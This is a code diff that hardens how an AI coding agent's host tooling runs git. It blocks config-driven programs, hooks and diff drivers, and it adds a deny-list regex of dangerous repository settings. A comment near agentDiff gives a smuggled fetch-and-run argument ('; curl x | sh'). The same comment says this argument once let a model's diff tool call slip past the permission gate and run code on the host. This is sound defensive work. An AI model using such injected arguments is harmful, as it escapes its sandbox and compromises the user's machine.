@@ -1,7 +1,7 @@
 import { existsSync, readFileSync, statSync } from "node:fs";
 import { join } from "node:path";
 import { runShell, type ShellResult } from "./shell";
-import type { GitOp } from "./git-ops";
+import { gitArgProblem, type GitOp } from "./git-ops";
 
 // Re-exported so callers that already import them from here keep working.
 export { READ_ONLY_OPS, type GitOp } from "./git-ops";
@@ -44,19 +44,85 @@ function quote(value: string): string {
   return `'${value.replace(/'/g, `'\\''`)}'`;
 }
 
+/**
+ * Every git invocation on the host goes through this prefix.
+ *
+ * Git runs programs named in configuration: core.fsmonitor on every status,
+ * hooks on commit, an external diff driver on diff. The repository's own
+ * .git/config is inside the workspace, and so is anything a sandboxed command
+ * or a file tool managed to write there. Command-line `-c` outranks every
+ * config file, so these settings hold whatever the repository says.
+ * Diff commands also pass --no-ext-diff and --no-textconv (see DIFF_SAFE).
+ */
+const HARDEN =
+  "-c core.fsmonitor=false -c core.hooksPath=/dev/null -c core.untrackedCache=false " +
+  "-c core.pager=cat -c protocol.ext.allow=never";
+
+/** Passed to every diff so no configured diff driver or textconv runs. */
+const DIFF_SAFE = "--no-ext-diff --no-textconv";
+
+/** `git` with the hardening prefix. Exported so other host callers use it. */
+export function gitCommand(rest: string): string {
+  return `git ${HARDEN} ${rest}`;
+}
+
+function failed(message: string): ShellResult {
+  return { ok: false, code: 1, stdout: "", stderr: message, timedOut: false };
+}
+
+/**
+ * Repository-local settings that make git run a program.
+ *
+ * The `-c` prefix pins the ones that have fixed names, but filter, textconv
+ * and merge drivers are named by the repository, so they cannot be pinned in
+ * advance. A workspace whose own config names one is refused instead: the
+ * sandboxed shell can write into the workspace, and the host runs git there.
+ * Git LFS's standard driver is allowed because it is the one legitimate case
+ * that turns up in ordinary repositories.
+ */
+const DANGEROUS_KEY =
+  /^(?:filter\.[^.]+\.(?:clean|smudge|process)|diff\.[^.]+\.(?:textconv|command)|merge\.[^.]+\.driver|core\.(?:fsmonitor|hookspath|sshcommand|editor|pager|askpass|gitproxy|alternaterefscommand)|include\.path|includeif\..*|uploadpack\..*|receivepack\..*|sequence\.editor|gpg\..*program|credential\..*helper|remote\..*\.(?:uploadpack|receivepack|vcs))$/i;
+const LFS_VALUE = /^git-lfs (?:clean|smudge|filter-process)(?: -- %f)?(?: --skip)?$/;
+
+/** Why this repository's local config is unsafe to run git against, or null. */
+export async function repoConfigProblem(root: string): Promise<string | null> {
+  const listed = await runShell(gitCommand("config --local --no-includes --list"), {
+    cwd: root,
+    timeoutMs: 15_000,
+  });
+  // No local config (or not a repository) means nothing to object to.
+  if (!listed.ok) return null;
+  for (const line of listed.stdout.split("\n")) {
+    const eq = line.indexOf("=");
+    const key = (eq === -1 ? line : line.slice(0, eq)).trim();
+    const value = eq === -1 ? "" : line.slice(eq + 1).trim();
+    if (!key || !DANGEROUS_KEY.test(key)) continue;
+    if (/^filter\.lfs\./i.test(key) && LFS_VALUE.test(value)) continue;
+    if (/^core\.(?:fsmonitor|pager|hookspath)$/i.test(key) && /^(?:false|cat|\/dev\/null)?$/i.test(value)) continue;
+    return (
+      `This repository's .git/config sets ${key}, which makes git run a program. ` +
+      "Git was not run here. Remove that setting if you did not add it."
+    );
+  }
+  return null;
+}
+
 export async function git(
   root: string,
   op: GitOp,
   args: string[] = [],
   opts: { timeoutMs?: number } = {},
 ): Promise<ShellResult> {
-  const command = `git ${op} ${args.map(quote).join(" ")}`.trim();
+  const problem = gitArgProblem(op, args) ?? (await repoConfigProblem(root));
+  if (problem) return failed(problem);
+  const safety = op === "diff" || op === "show" || op === "log" ? ` ${DIFF_SAFE}` : "";
+  const command = gitCommand(`${op}${safety} ${args.map(quote).join(" ")}`).trim();
   return runShell(command, { cwd: root, timeoutMs: opts.timeoutMs ?? 60_000 });
 }
 
 /** Files git reports as changed, staged or not, relative to the repo root. */
 export async function changedFiles(root: string): Promise<string[]> {
-  const result = await runShell("git status --porcelain", { cwd: root, timeoutMs: 30_000 });
+  const result = await runShell(gitCommand("status --porcelain"), { cwd: root, timeoutMs: 30_000 });
   if (!result.ok) return [];
   return result.stdout
     .split("\n")
@@ -81,28 +147,33 @@ export interface CheckpointResult {
 export async function checkpoint(root: string, description: string): Promise<CheckpointResult> {
   if (!isRepo(root)) return { ok: false, sha: null, message: "Not a git repository." };
 
+  const unsafe = await repoConfigProblem(root);
+  if (unsafe) return { ok: false, sha: null, message: unsafe };
+
   const changed = await changedFiles(root);
   if (changed.length === 0) return { ok: true, sha: null, message: "Nothing to check point." };
 
-  const add = await runShell("git add -A", { cwd: root, timeoutMs: 60_000 });
+  const add = await runShell(gitCommand("add -A"), { cwd: root, timeoutMs: 60_000 });
   if (!add.ok) return { ok: false, sha: null, message: add.stderr || "git add failed." };
 
   const subject = `${CHECKPOINT_PREFIX} ${description}`.slice(0, 200);
   // Identity is supplied per-invocation rather than written into the repo's
   // config, so checkpointing never mutates the user's git settings.
   const commit = await runShell(
-    `git -c user.name='DevStation agent' -c user.email='agent@devstation.online' commit -m ${quote(subject)}`,
+    gitCommand(
+      `-c user.name='DevStation agent' -c user.email='agent@devstation.online' commit --no-verify -m ${quote(subject)}`,
+    ),
     { cwd: root, timeoutMs: 60_000 },
   );
   if (!commit.ok) return { ok: false, sha: null, message: commit.stderr || "git commit failed." };
 
-  const head = await runShell("git rev-parse HEAD", { cwd: root, timeoutMs: 30_000 });
+  const head = await runShell(gitCommand("rev-parse HEAD"), { cwd: root, timeoutMs: 30_000 });
   return { ok: true, sha: head.stdout.trim() || null, message: subject };
 }
 
 /** Is HEAD a commit this agent made? */
 export async function headIsCheckpoint(root: string): Promise<boolean> {
-  const result = await runShell("git log -1 --pretty=%s", { cwd: root, timeoutMs: 30_000 });
+  const result = await runShell(gitCommand("log -1 --pretty=%s"), { cwd: root, timeoutMs: 30_000 });
   return result.ok && result.stdout.trim().startsWith(CHECKPOINT_PREFIX);
 }
 
@@ -117,6 +188,8 @@ export async function headIsCheckpoint(root: string): Promise<boolean> {
 export async function undoCheckpoint(root: string): Promise<{ ok: boolean; message: string }> {
   if (!isRepo(root))
     return { ok: false, message: "Not a git repository, so there is nothing to undo." };
+  const unsafe = await repoConfigProblem(root);
+  if (unsafe) return { ok: false, message: unsafe };
   if (!(await headIsCheckpoint(root))) {
     return {
       ok: false,
@@ -125,8 +198,8 @@ export async function undoCheckpoint(root: string): Promise<{ ok: boolean; messa
         "Undo only ever rewinds the agent's own checkpoints.",
     };
   }
-  const subject = await runShell("git log -1 --pretty=%s", { cwd: root, timeoutMs: 30_000 });
-  const reset = await runShell("git reset --hard HEAD~1", { cwd: root, timeoutMs: 60_000 });
+  const subject = await runShell(gitCommand("log -1 --pretty=%s"), { cwd: root, timeoutMs: 30_000 });
+  const reset = await runShell(gitCommand("reset --hard HEAD~1"), { cwd: root, timeoutMs: 60_000 });
   if (!reset.ok) return { ok: false, message: reset.stderr || "git reset failed." };
   return { ok: true, message: `Undid ${subject.stdout.trim()}` };
 }
@@ -141,7 +214,7 @@ export async function undoCheckpoint(root: string): Promise<{ ok: boolean; messa
  */
 export async function checkpointBase(root: string): Promise<string | null> {
   if (!isRepo(root)) return null;
-  const log = await runShell("git log --pretty=%H%x09%s -n 200", { cwd: root, timeoutMs: 30_000 });
+  const log = await runShell(gitCommand("log --pretty=%H%x09%s -n 200"), { cwd: root, timeoutMs: 30_000 });
   if (!log.ok) return null;
   for (const line of log.stdout.split("\n")) {
     const [sha, ...rest] = line.split("\t");
@@ -172,8 +245,10 @@ export async function agentDiff(root: string, extra: string[] = []): Promise<She
   // run `git {"op":"diff","args":["; curl x | sh"]}` and execute anything it
   // liked on the host. The gate did not help, because `diff` classifies as
   // project.inspect, which never asks. Verified exploitable before the fix.
+  const problem = gitArgProblem("diff", extra) ?? (await repoConfigProblem(root));
+  if (problem) return failed(problem);
   const args = extra.length > 0 ? ` ${extra.map(quote).join(" ")}` : "";
-  const diff = await runShell(base ? `git diff ${base}${args}` : `git diff HEAD${args}`, {
+  const diff = await runShell(gitCommand(`diff ${DIFF_SAFE} ${base ?? "HEAD"}${args}`), {
     cwd: root,
     timeoutMs: 60_000,
   });
@@ -181,7 +256,7 @@ export async function agentDiff(root: string, extra: string[] = []): Promise<She
   // A file the agent has just created is untracked, and `git diff` says
   // nothing about untracked files. Leaving them out would reproduce the exact
   // confusion this function exists to prevent, one turn earlier.
-  const untracked = await runShell("git ls-files --others --exclude-standard", {
+  const untracked = await runShell(gitCommand("ls-files --others --exclude-standard"), {
     cwd: root,
     timeoutMs: 30_000,
   });
@@ -195,11 +270,13 @@ export async function agentDiff(root: string, extra: string[] = []): Promise<She
 }
 
 export async function agentStatus(root: string): Promise<ShellResult> {
-  const status = await runShell("git status --short", { cwd: root, timeoutMs: 30_000 });
+  const unsafe = await repoConfigProblem(root);
+  if (unsafe) return failed(unsafe);
+  const status = await runShell(gitCommand("status --short"), { cwd: root, timeoutMs: 30_000 });
   const base = await checkpointBase(root);
   if (!base) return status;
 
-  const since = await runShell(`git diff --name-status ${base}`, { cwd: root, timeoutMs: 30_000 });
+  const since = await runShell(gitCommand(`diff ${DIFF_SAFE} --name-status ${base}`), { cwd: root, timeoutMs: 30_000 });
   const changed = since.stdout.trim();
   if (!changed) return status;
 
@@ -215,7 +292,7 @@ export async function agentStatus(root: string): Promise<ShellResult> {
 /** The agent's checkpoints, newest first. */
 export async function listCheckpoints(root: string, limit = 20): Promise<string[]> {
   if (!isRepo(root)) return [];
-  const result = await runShell(`git log -${limit} --pretty=%h%x09%s`, {
+  const result = await runShell(gitCommand(`log -${Math.max(1, Math.floor(limit))} --pretty=%h%x09%s`), {
     cwd: root,
     timeoutMs: 30_000,
   });
